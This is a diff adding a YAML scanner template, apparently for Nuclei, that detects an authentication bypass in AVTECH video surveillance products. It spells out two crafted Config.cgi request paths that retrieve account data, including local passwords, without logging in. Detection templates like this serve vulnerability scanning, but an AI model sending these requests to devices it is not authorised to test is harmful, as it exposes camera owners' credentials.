@@ -1,0 +1,31 @@
+id: avtech-auth-bypass
+info:
+  name: AVTECH Video Surveillance Product - Authentication Bypass
+  severity: high
+  tags:
+  - exposure
+  - avtech
+  - auth-bypass
+  - password
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/cgi-bin/user/Config.cgi?.cab&action=get&category=Account.*'
+  - '{{BaseURL}}/cgi-bin/user/Config.cgi?/nobody&action=get&category=Account.*'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Account.Maxuser=
+    - Account.LocalPassword=
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/plain
+  - type: status
+    status:
+    - 200
